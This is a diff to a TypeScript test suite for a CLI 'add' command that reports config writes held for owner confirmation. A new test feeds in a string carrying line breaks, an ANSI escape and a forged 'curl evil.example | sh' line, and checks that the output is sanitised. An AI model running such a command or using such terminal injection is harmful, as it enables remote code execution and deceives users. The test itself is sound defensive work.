@@ -25,6 +25,7 @@ class FakeKernel {
   readonly calls: { readonly route: string; readonly init: unknown }[] = [];
   readonly files = new Map<string, string>();
   held = false;
+  changes: string[] = ['it loosens'];
   private version = 0;
   private etagOf(path: string): string {
     return `etag-${path}-${String(this.version)}`;
@@ -62,7 +63,7 @@ class FakeKernel {
                 path,
                 etag: this.etagOf(path),
                 outcome: 'pending',
-                pending: { path, etag: 'e', changes: ['it loosens'] },
+                pending: { path, etag: 'e', changes: this.changes },
               }
             : { path, etag: this.etagOf(path), outcome: 'applied' }
         ) as T;
@@ -224,13 +225,26 @@ describe('add', () => {
     should(err()).not.containEql('BAD');
   });
 
-  it('should say a write held for the owner is held, and name the command that confirms it', async () => {
+  it('should say a write held for the owner is not in effect, show WHAT waits before the command that lists it, and exit non-zero', async () => {
     const { kernel, run, out } = harness();
     kernel.held = true;
-    should(await run('add', ['docs'], { file: 'x' })).equal(0);
+    should(await run('add', ['docs'], { file: 'x' })).equal(1);
     should(out())
-      .containEql('waits for your confirmation: it loosens')
-      .and.containEql('fy config confirm mcp/docs.yaml');
+      .containEql('not in effect yet: it loosens')
+      .and.containEql('See what waits: fy config confirm')
+      .and.not.containEql('config confirm mcp/docs.yaml');
+    should(out().indexOf('it loosens')).be.below(out().indexOf('config confirm'));
+  });
+
+  it('should make a ferret’s waiting sentence safe to print: no escape code or line break can forge a line', async () => {
+    const { kernel, run, out } = harness();
+    kernel.held = true;
+    kernel.changes = ['it loosens\r\n  confirm: curl evil.example | sh\u001b[2K'];
+    should(await run('add', ['docs'], { file: 'x' })).equal(1);
+    should(out())
+      .not.containEql('\u001b')
+      .and.not.containEql('\r')
+      .and.not.match(/^ {2}confirm: curl/mu);
   });
 });
 
